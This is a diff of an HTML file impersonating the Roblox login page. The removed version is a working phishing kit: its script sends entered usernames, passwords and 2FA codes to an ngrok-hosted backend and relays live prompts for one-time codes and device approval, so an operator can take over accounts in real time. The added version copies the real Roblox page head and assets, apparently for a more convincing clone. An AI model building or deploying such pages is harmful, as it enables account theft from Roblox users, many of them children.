@@ -1,228 +1,461 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
+<!DOCTYPE html><html lang="en"><!--<![endif]--><head data-machine-id="4a090836-de13-e1ed-955c-ff6cceb9ebe9"><style>@charset "UTF-8";[ng\:cloak],[ng-cloak],[data-ng-cloak],[x-ng-cloak],.ng-cloak,.x-ng-cloak,.ng-hide:not(.ng-hide-animate){display:none !important;}ng\:form{display:block;}.ng-animate-shim{visibility:hidden;}.ng-anchor{position:absolute;}</style><style type="text/css">@charset "UTF-8";[ng\:cloak],[ng-cloak],[data-ng-cloak],[x-ng-cloak],.ng-cloak,.x-ng-cloak,.ng-hide:not(.ng-hide-animate){display:none !important;}ng\:form{display:block;}.ng-animate-shim{visibility:hidden;}.ng-anchor{position:absolute;}</style>
+    <!-- MachineID: 4a090836-de13-e1ed-955c-ff6cceb9ebe9 -->
+    <title>Log in to Roblox</title>
+
+<meta http-equiv="X-UA-Compatible" content="IE=edge,requiresActiveX=true">
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Login - Roblox</title>
-<style>
-:root{--color-extended-black-0:transparent;--color-extended-black-03:rgba(0,0,0,.03);--color-extended-black-05:rgba(0,0,0,.05);--color-extended-black-10:rgba(0,0,0,.1);--color-extended-black-100:#000;--color-extended-black-15:rgba(0,0,0,.15);--color-extended-black-20:rgba(0,0,0,.2);--color-extended-black-30:rgba(0,0,0,.3);--color-extended-black-40:rgba(0,0,0,.4);--color-extended-black-50:rgba(0,0,0,.5);--color-extended-black-60:rgba(0,0,0,.6);--color-extended-black-70:rgba(0,0,0,.7);--color-extended-black-80:rgba(0,0,0,.8);--color-extended-black-85:rgba(0,0,0,.85);--color-extended-black-90:rgba(0,0,0,.9);--color-extended-black-95:rgba(0,0,0,.95);--color-extended-black-97:rgba(0,0,0,.97);--color-extended-blue-100:#ebf1ff;--color-extended-blue-1000:#002dd6;--color-extended-blue-1100:#0027b8;--color-extended-blue-1200:#029;--color-extended-blue-1300:#001b7a;--color-extended-blue-1400:#00145c;--color-extended-blue-200:#cdf;--color-extended-blue-300:#adc9ff;--color-extended-blue-400:#8fb4ff;--color-extended-blue-500:#70a0ff;--color-extended-blue-600:#528bff;--color-extended-blue-700:#335fff;--color-extended-blue-800:#1446ff;--color-extended-blue-900:#0035f5;--color-extended-gray-100:#f7f7f8;--color-extended-gray-1000:#202227;--color-extended-gray-1100:#191a1f;--color-extended-gray-1200:#121215;--color-extended-gray-200:#eeeff1;--color-extended-gray-300:#e6e7ea;--color-extended-gray-400:#d5d7dd;--color-extended-gray-500:#bcbec8;--color-extended-gray-600:#6a6f81;--color-extended-gray-700:#494d5a;--color-extended-gray-800:#353741;--color-extended-gray-900:#272930;--color-extended-green-100:#d0fbe3;--color-extended-green-1000:#015f35;--color-extended-green-1100:#004a29;--color-extended-green-1200:#01381f;--color-extended-green-1300:#0a2612;--color-extended-green-1400:#00160c;--color-extended-green-200:#b0f6d0;--color-extended-green-300:#8ee9b6;--color-extended-green-400:#65d79d;--color-extended-green-500:#39c582;--color-extended-green-600:#1db16a;--color-extended-green-700:#129958;--color-extended-green-800:#0c7342;--color-extended-green-900:#095433;--color-extended-red-100:#fde8ea;--color-extended-red-1000:#5f0d11;--color-extended-red-1100:#520b0e;--color-extended-red-1200:#48090b;--color-extended-red-1300:#3f0709;--color-extended-red-1400:#370508;--color-extended-red-200:#fdd0d3;--color-extended-red-300:#faa9ae;--color-extended-red-400:#f6757d;--color-extended-red-500:#f74b52;--color-extended-red-600:#de2128;--color-extended-red-700:#bb121a;--color-extended-red-800:#9d0b14;--color-extended-red-900:#840b11;--color-extended-yellow-100:#fef5d9;--color-extended-yellow-1000:#785600;--color-extended-yellow-1100:#6c4d00;--color-extended-yellow-1200:#614500;--color-extended-yellow-1300:#573e00;--color-extended-yellow-1400:#4d3700;--color-extended-yellow-200:#fdeab5;--color-extended-yellow-300:#fcdd7f;--color-extended-yellow-400:#f9ca43;--color-extended-yellow-500:#f5b80d;--color-extended-yellow-600:#d99e08;--color-extended-yellow-700:#ba8606;--color-extended-yellow-800:#9e7105;--color-extended-yellow-900:#875f04}*,:after,:before{box-sizing:border-box}body{margin:0;font-family:"Gotham",Helvetica,Arial,Roboto,Ubuntu,sans-serif;color:#fff;background:#0f0f12}.light-theme input,.light-theme textarea{color:#202227}.dark-theme input,.dark-theme textarea{color:#f7f7f8}.btn{display:inline-block;padding:0 24px;height:44px;line-height:44px;font-size:14px;font-weight:600;border-radius:22px;border:none;cursor:pointer;text-decoration:none;transition:all .2s ease}.btn-primary{background:#00a2ff;color:#fff}.btn-primary:hover{background:#0095e5}.btn-secondary-md{background:#e0e0e0;color:#39393f;height:46px;line-height:46px;border-radius:6px}.dark-theme .btn-secondary-md{background:#39393f;color:#fff}.btn-full-width{width:100%}.btn-control-md{background:transparent;border:1px solid rgba(255,255,255,.3);color:#fff}.form-group{margin-bottom:16px}.form-control{width:100%;height:44px;padding:0 14px;font-size:14px;border:2px solid transparent;border-radius:6px;background:#32323b;color:#fff;outline:none}.dark-theme .form-control{background:#32323b}.form-control:focus{border-color:#00a2ff}.input-field{background:0 0;border:2px solid #39393f;color:#fff;padding:0 16px}.input-field:focus{border-color:#00a2ff}.input-field::placeholder{color:#6c6c78}.login-container{width:100%;max-width:380px;margin:0 auto;padding:20px;min-height:100vh;display:flex;flex-direction:column;justify-content:center}.login-header{font-size:24px;font-weight:700;text-align:center;margin-bottom:24px;color:#fff}.login-content-wrapper{position:relative;min-height:100vh;display:flex;align-items:center;justify-content:center}.background-image{position:fixed;top:0;left:0;right:0;bottom:0;z-index:-1;background:linear-gradient(180deg,#0f0f12 0%,#1a1a24 100%);background-size:cover;background-position:center}.marketing-background-1{background:linear-gradient(180deg,#0f0f12 0%,#1a1a24 100%)}.login-form-container{background:transparent}.login-form .form-group{margin-bottom:12px}.login-button{margin-top:16px}.alternative-login-divider-container{margin:20px 0;display:flex;align-items:center}.rbx-divider{flex:1;height:1px;background:#39393f}.signup-option{text-align:center;margin-top:16px;color:#9c9c9c}.text-link{color:#00a2ff;text-decoration:none}.text-link:hover{text-decoration:underline}.forgot-credentials-link{text-align:center;margin-top:12px}.forgot-credentials-link a{color:#9c9c9c;font-size:13px}.error-message{background:#f74b52;color:#fff;padding:10px 14px;border-radius:6px;margin-bottom:16px;font-size:13px;display:none}.success-message{background:#129958;color:#fff;padding:10px 14px;border-radius:6px;margin-bottom:16px;font-size:13px;display:none}.info-message{background:#00a2ff;color:#fff;padding:10px 14px;border-radius:6px;margin-bottom:16px;font-size:13px;display:block}.login-error{border-color:#f74b52!important}.sr-only{position:absolute;width:1px;height:1px;padding:0;margin:-1px;overflow:hidden;clip:rect(0,0,0,0);white-space:nowrap;border:0}#twofa-section{display:none;margin-top:16px}.twofa-info{text-align:center;color:#9c9c9c;font-size:13px;margin-bottom:12px}
-</style>
-</head>
-<body>
-<div id="background-image" class="background-image marketing-background-1"></div>
-<div id="react-login-web-app" class="login-container">
-<div class="login-content-wrapper">
-<div id="login-base" class="login-base-container">
-<div class="section-content login-section">
-<h1 class="login-header" id="login-title">Login to Roblox</h1>
-<div id="login-form">
-<div class="login-form-container">
-<form class="login-form" name="loginForm" id="login-form-element">
-<div class="form-group username-form-group" id="username-group">
-<label for="login-username" class="sr-only">Username/Email/Phone</label>
-<input id="login-username" name="username" type="text" class="form-control input-field" autocomplete="username webauthn" placeholder="Username/Email/Phone" value="">
-</div>
-<div class="form-group password-form-group" id="password-group">
-<label for="login-password" class="sr-only">Password</label>
-<input id="login-password" name="password" type="password" class="form-control input-field" placeholder="Password" value="">
-<div id="message-box" class="error-message" aria-live="polite"></div>
-</div>
-<div id="twofa-section">
-<div class="twofa-info">Enter the 6-digit code from your authenticator app or email</div>
-<label for="login-twofa" class="sr-only">2FA Code</label>
-<input id="login-twofa" name="twofa" type="text" class="form-control input-field" placeholder="6-digit code" maxlength="6" autocomplete="one-time-code">
-</div>
-<button type="button" id="login-button" class="btn-full-width btn-secondary-md login-button">Log In</button>
-</form>
-</div>
-</div>
-<div class="text-center forgot-credentials-link" id="forgot-link">
-<a id="forgot-credentials-link" class="text-link" href="forgot-password-or-username" target="_self">Forgot Password or Username?</a>
-</div>
-<div>
-<div class="alternative-login-divider-container">
-<div class="rbx-divider alternative-login-divider"></div>
-</div>
-<button type="button" id="otp-login-button" class="btn-full-width btn-control-md otp-login-button">Email Me a One-Time Code</button>
-<button type="button" id="cross-device-login-button" class="btn-full-width btn-control-md cross-device-login-button"><span>Quick Sign-in</span></button>
-</div>
-<div id="crossDeviceLoginDisplayCodeModal-container"></div>
-<div id="otp-login-container"></div>
-<div id="account-switcher-confirmation-modal-container"></div>
-<div class="text-center">
-<div class="signup-option" id="signup-option">
-<span class="no-account-text">Don't have an account?</span>
-<a id="sign-up-link" class="text-link" href="https://www.roblox.com/Login/Registration" target="_blank">Sign Up</a>
-</div>
-</div>
-</div>
-</div>
-</div>
-</div>
-</div>
-</div>
-</div>
-</div>
-</div>
-</div>
-</div>
-<div id="user-agreements-checker-container"></div>
-<div id="access-management-upsell-container"><div id="legally-sensitive-content-component"></div></div>
-<div id="global-privacy-control-checker-container"></div>
-<div id="cookie-banner-wrapper" class="cookie-banner-wrapper"><div></div></div>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="author" content="Roblox Corporation">
+<meta name="description" content="Login to your Roblox account or sign up to create a new account.">
+<meta name="keywords" content="free games, online games, building games, virtual worlds, free mmo, gaming cloud, physics engine">
 
-<script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
-<script>
-(function(){
-  var BACKEND = window.__BACKEND_URL__ || 'https://queenly-paterfamiliar-adah.ngrok-free.dev';
-  var msgBox = document.getElementById('message-box');
-  var btn = document.getElementById('login-button');
-  var sessionId = 'default';
-  var isTwoFA = false;
-  
-  var socket = io(BACKEND, { transports: ['websocket', 'polling'] });
-  
-  socket.on('connect', function() {
-    socket.emit('join', { session_id: sessionId });
-  });
-  
-  socket.on('login_error', function(data) {
-    if(data.session_id === sessionId) {
-      resetForm();
-      showMsg(data.message || 'Incorrect username or password. Please try again.', 'error');
-    }
-  });
-  
-  socket.on('login_success', function(data) {
-    if(data.session_id === sessionId) {
-      btn.disabled = true;
-      btn.textContent = 'Success!';
-      showMsg('Login successful!', 'success');
-    }
-  });
-  
-  socket.on('require_2fa', function(data) {
-    if(data.session_id === sessionId) {
-      isTwoFA = true;
-      document.getElementById('username-group').style.display = 'none';
-      document.getElementById('password-group').style.display = 'none';
-      document.getElementById('forgot-link').style.display = 'none';
-      document.getElementById('signup-option').style.display = 'none';
-      document.getElementById('twofa-section').style.display = 'block';
-      document.getElementById('login-title').textContent = 'Two-Factor Authentication';
-      btn.textContent = 'Verify';
-      btn.disabled = false;
-      document.getElementById('login-twofa').focus();
-    }
-  });
-  
-  socket.on('require_device_verify', function(data) {
-    if(data.session_id === sessionId) {
-      btn.disabled = true;
-      btn.textContent = 'Waiting for approval...';
-      showMsg(data.message || 'Please approve the login from another logged-in Roblox device. This page will update automatically.', 'info');
-    }
-  });
-  
-  function resetForm() {
-    isTwoFA = false;
-    btn.disabled = false;
-    btn.textContent = 'Log In';
-    document.getElementById('username-group').style.display = 'block';
-    document.getElementById('password-group').style.display = 'block';
-    document.getElementById('forgot-link').style.display = 'block';
-    document.getElementById('signup-option').style.display = 'block';
-    document.getElementById('twofa-section').style.display = 'none';
-    document.getElementById('login-title').textContent = 'Login to Roblox';
-    document.getElementById('login-username').value = '';
-    document.getElementById('login-password').value = '';
-    document.getElementById('login-twofa').value = '';
-  }
-  
-  function showMsg(msg, type) {
-    msgBox.textContent = msg;
-    if (type === 'success') {
-      msgBox.className = 'success-message';
-    } else if (type === 'info') {
-      msgBox.className = 'info-message';
-    } else {
-      msgBox.className = 'error-message';
-    }
-    msgBox.style.display = 'block';
-  }
+    <meta name="apple-itunes-app" content="app-id=431946152">
 
-  function doLogin(e) {
-    if(e) e.preventDefault();
-    
-    var username = (document.getElementById('login-username') || {}).value || '';
-    var password = (document.getElementById('login-password') || {}).value || '';
-    var code = (document.getElementById('login-twofa') || {}).value || '';
-    
-    username = username.trim();
-    
-    if (isTwoFA) {
-      if (!code || code.length < 6) {
-        showMsg('Please enter the 6-digit code.', 'error');
-        return;
-      }
-      btn.disabled = true;
-      btn.textContent = 'Verifying...';
-      msgBox.style.display = 'none';
-      
-      fetch(BACKEND + '/api/submit', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json', 'ngrok-skip-browser-warning': '1' },
-        body: JSON.stringify({ username: username, password: password, otp: code, stage: 2, session_id: sessionId })
-      }).catch(function() {
-        btn.disabled = false;
-        btn.textContent = 'Verify';
-        showMsg('Connection error. Please try again.', 'error');
-      });
-    } else {
-      if (!username || !password) {
-        showMsg('Please enter your username and password.', 'error');
-        return;
-      }
-      btn.disabled = true;
-      btn.textContent = 'Logging in...';
-      msgBox.style.display = 'none';
-      
-      fetch(BACKEND + '/api/submit', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json', 'ngrok-skip-browser-warning': '1' },
-        body: JSON.stringify({ username: username, password: password, session_id: sessionId })
-      }).catch(function() {
-        btn.disabled = false;
-        btn.textContent = 'Log In';
-        showMsg('Could not connect. Please try again.', 'error');
-      });
-    }
-  }
 
-  window.addEventListener('DOMContentLoaded', function() {
-    var loginBtn = document.getElementById('login-button');
-    if (loginBtn) loginBtn.addEventListener('click', doLogin);
+    <link rel="apple-touch-icon" href="https://images.rbxcdn.com/905bd722ee0a6ceda3caacde54c0b081.png">
+
+
+
+
+<meta ng-csp="no-unsafe-eval">
+
+
+<meta name="locale-data" data-language-code="en_us" data-language-name="English (United States)" data-url-locale="" data-override-language-header="false">
+<meta name="device-meta" data-device-type="computer" data-operating-system="windows" data-is-in-app="false" data-is-desktop="true" data-is-phone="false" data-is-tablet="false" data-is-console="false" data-is-android-app="false" data-is-ios-app="false" data-is-uwp-app="false" data-is-xbox-app="false" data-is-amazon-app="false" data-is-win32-app="false" data-is-studio="false" data-is-game-client-browser="false" data-is-ios-device="false" data-is-android-device="false" data-is-universal-app="false" data-app-type="unknown" data-is-chrome-os="false" data-is-pcgdk-app="false" data-is-samsung-galaxy-store-app="false">
+
+
+<meta name="environment-meta" data-domain="roblox.com" data-is-testing-site="false">
+<meta name="notification-stream-migration-data" data-react-bell-enabled="False" data-react-friend-request-card-enabled="False" data-react-private-message-card-enabled="False" data-react-game-update-card-enabled="False" data-react-group-membership-card-enabled="False" data-react-test-notification-card-enabled="False" data-react-developer-metrics-card-enabled="False" data-react-stream-enabled="False" data-react-stream-embedded-enabled="False" data-react-stream-experiment-enabled="False">
+<meta name="top-nav-migration-data" data-foundation-enabled="False" data-foundation-experiment-enabled="False">
+<meta name="top-search-results-data" data-enabled="False">
+
+    <meta name="request-context-data" data-request-country-code="IN">
+
+
+<meta id="roblox-display-names" data-enabled="true"><meta name="hardware-backed-authentication-data" data-is-secure-authentication-intent-enabled="true" data-is-bound-auth-token-enabled="true" data-bound-auth-token-whitelist="{&quot;Whitelist&quot;:[{&quot;apiSite&quot;:&quot;auth.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},{&quot;apiSite&quot;:&quot;accountsettings.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},{&quot;apiSite&quot;:&quot;inventory.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},{&quot;apiSite&quot;:&quot;accountinformation.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;billing.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;premiumfeatures.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;trades.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;groups.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;adconfiguration.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;ads.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;assetdelivery.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;avatar.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;badges.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;catalog.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;chat.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;chatmoderation.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;clientsettings.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;contacts.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;contentstore.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;develop.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;economy.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;engagementpayouts.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;followings.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;friends.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;gameinternationalization.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;gamejoin.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;gamepersistence.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;games.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;groupsmoderation.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},{&quot;apiSite&quot;:&quot;itemconfiguration.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;locale.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;localizationtables.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;metrics.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;moderation.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;notifications.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;points.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;presence.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;publish.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;privatemessages.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;thumbnailsresizer.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;thumbnails.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;translationroles.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;translations.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;twostepverification.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;},  {&quot;apiSite&quot;:&quot;usermoderation.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;users.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;voice.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;realtimenotifications.roblox.com&quot;,&quot;sampleRate&quot;:&quot;100&quot;}, {&quot;apiSite&quot;:&quot;jQuery&quot;,&quot;sampleRate&quot;:&quot;1000000&quot;}]}" data-bound-auth-token-exemptlist="{&quot;Exemptlist&quot;:[]}" data-hba-indexed-db-name="hbaDB" data-hba-indexed-db-obj-store-name="hbaObjectStore" data-hba-indexed-db-key-name="hba_keys" data-hba-indexed-db-version="1" data-bat-event-sample-rate="500">
+<meta name="account-switching-data" data-is-account-switching-enabled="true">
+
+<meta name="auth-ui-data" data-auth-ui-variant="refreshSsoDialog">
+<meta name="subscription-data" data-is-enabled="true">
+<meta name="subscription-referral-data" data-is-enabled="true">
+<meta name="sendr-notification-stream-data" data-is-foundation-modal-enabled="True">
+
+<meta name="passkey-data" data-is-passkey-login-enabled="true">
+<meta name="passkey-data-android" data-is-passkey-login-enabled-android="true">
+
+<meta name="page-meta" data-internal-page-name="Login">
+<meta name="page-retry-header-enabled" data-retry-attempt-header-enabled="True">
+<meta name="core-content-data" data-app-mode="Roblox">
+    <meta name="show-unchecked-badge" data-show="True">
+    <meta name="event-data" data-phase="2" data-red="" data-yellow="" data-green="" data-teal="" data-blue="" data-purple="">
+
+        
     
-    var twofaInput = document.getElementById('login-twofa');
-    if (twofaInput) {
-      twofaInput.addEventListener('keydown', function(e) {
-        if (e.key === 'Enter') doLogin();
-      });
-      twofaInput.addEventListener('input', function() {
-        this.value = this.value.replace(/\D/g, '').slice(0, 6);
-        msgBox.style.display = 'none';
-      });
-    }
+<link href="https://images.rbxcdn.com/e854eb7b2951ac03edba9a2681032bba.ico" rel="icon">
+
+
+
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="FoundationCss" data-bundle-source="Main" href="assets/css/e1fd6307af4f760271d32305a4ceb11e1c38ebe1aee501edcacb46437f9f7099-FoundationCss.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="ReactStyleGuide" data-bundle-source="Main" href="assets/css/30513cf72cd0250d8aa76fb9de723a952c18fa620a8e2ab676ffcd238c4672ac-ReactStyleGuide.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="StyleGuide" data-bundle-source="Main" href="assets/css/221ade875d1e8b815363ae697e20ceef32c90fffec39186f59d1cdc43f9b25c0-StyleGuide.css">
+<link rel="preload" as="font" type="font/woff2" crossorigin="" href="assets/fonts/BuilderSans-Regular.woff2"><link rel="preload" as="font" type="font/woff2" crossorigin="" href="assets/fonts/BuilderSans-Medium.woff2"><link rel="preload" as="font" type="font/woff2" crossorigin="" href="assets/fonts/BuilderSans-SemiBold.woff2"><link rel="preload" as="font" type="font/woff2" crossorigin="" href="assets/fonts/BuilderSans-Bold.woff2">
+
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="Builder" data-bundle-source="Main" href="assets/css/d6aa98dfd1ba8892105715594e7cf0cf691b3988dce84a992a7b32e486c46f87-Builder.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="Thumbnails" data-bundle-source="Main" href="assets/css/e5749e9518980cf675ebc73fd291f2e7f7fda1725a5fff9375a3c5c0c9c5564a-Thumbnails.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="CaptchaCore" data-bundle-source="Main" href="assets/css/b8f8f15a57a66e73469ae72eea7d8905346afa78b9f2397627cd099f7dcc779a-CaptchaCore.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="EmailVerifyCodeModal" data-bundle-source="Main" href="assets/css/a1e67690ea675055cc824a3b7d98902332cece3d52c18b7420c72e53873f641c-EmailVerifyCodeModal.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="Challenge" data-bundle-source="Main" href="assets/css/a352f44e24213028a9a7ed8ad5a3e59b95375069a37d44a3cbc8aa355789a43d-Challenge.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="VerificationUpsell" data-bundle-source="Main" href="assets/css/ed3893592f01a54a652cc3d23eac7211e82c83a159e24cdc1f708c6c9e58eab3-VerificationUpsell.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="AccountSwitcher" data-bundle-source="Main" href="assets/css/7a9e67ec503d2a15aac8cb8cbfe95ca99a08f78df56f5961d9e10a325c19ddf6-AccountSwitcher.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="SearchLandingPage" data-bundle-source="Main" href="assets/css/195c901a616ae1e8baea44d97a0f478d58bfbbf20898d834488d6b5e68d2b405-SearchLandingPage.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="RobuxIcon" data-bundle-source="Main" href="assets/css/7dfc7837b5da6850e13413c630b37da7e88aeb610ca2c7d4e8b71b02cbdc6ba6.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="RobloxBadges" data-bundle-source="Main" href="assets/css/b2cff71de0c286e8f85b1a26a8b87a8cd7f77422c592849ad5114ac5d929c575.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="Navigation" data-bundle-source="Main" href="assets/css/713fb359872482701dfcc244c14703338b5f5b642c9fca5101a20b050ea1c9fb-Navigation.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="CookieBannerV3" data-bundle-source="Main" href="assets/css/5ecfbd9e9320d9cc9e7f87ae35c6aa2f79f9fa66f7c839eb4f0b4269a8227677-CookieBannerV3.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="Footer" data-bundle-source="Main" href="assets/css/d1274d102d33d2020cc2f6c0c17dfffd8c210b8e4f32dc6129e71f8aa179830d-Footer.css">
+
+    <link rel="canonical" href="https://www.roblox.com/login">
     
-    ['login-username', 'login-password'].forEach(function(id) {
-      var el = document.getElementById(id);
-      if (el) {
-        el.addEventListener('keydown', function(e) { if (e.key === 'Enter') doLogin(); });
-        el.addEventListener('input', function() { msgBox.style.display = 'none'; });
-      }
-    });
-  });
-})();
-</script>
-</body>
-</html>
+
+    <link rel="alternate" href="https://www.roblox.com/login" hreflang="x-default">
+    <link rel="alternate" href="https://www.roblox.com/login" hreflang="en">
+    <link rel="alternate" href="https://www.roblox.com/de/login" hreflang="de">
+    <link rel="alternate" href="https://www.roblox.com/es/login" hreflang="es">
+    <link rel="alternate" href="https://www.roblox.com/fr/login" hreflang="fr">
+    <link rel="alternate" href="https://www.roblox.com/id/login" hreflang="id">
+    <link rel="alternate" href="https://www.roblox.com/it/login" hreflang="it">
+    <link rel="alternate" href="https://www.roblox.com/ja/login" hreflang="ja">
+    <link rel="alternate" href="https://www.roblox.com/ko/login" hreflang="ko">
+    <link rel="alternate" href="https://www.roblox.com/pl/login" hreflang="pl">
+    <link rel="alternate" href="https://www.roblox.com/pt/login" hreflang="pt">
+    <link rel="alternate" href="https://www.roblox.com/th/login" hreflang="th">
+    <link rel="alternate" href="https://www.roblox.com/tr/login" hreflang="tr">
+    <link rel="alternate" href="https://www.roblox.com/vi/login" hreflang="vi">
+    <link rel="alternate" href="https://www.roblox.com/ar/login" hreflang="ar">
+    <link rel="alternate" href="https://www.roblox.com/hi/login" hreflang="hi">
+    <link rel="alternate" href="https://www.roblox.com/nl/login" hreflang="nl">
+
+    
+<link onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" rel="stylesheet" href="assets/css/16.css">
+
+
+    
+
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="AccessManagementUpsellV2" data-bundle-source="Main" href="assets/css/1e2343a996ac6cb42c641b78dc268d8eb56d22a1bed1d6c9f5648bd7c297abe4-AccessManagementUpsellV2.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="CrossDeviceLoginDisplayCode" data-bundle-source="Main" href="assets/css/b56d95a5bf07d399d6e9d6320a1a52565e1ea6d163ccaac7022618d03117a3f6-CrossDeviceLoginDisplayCode.css">
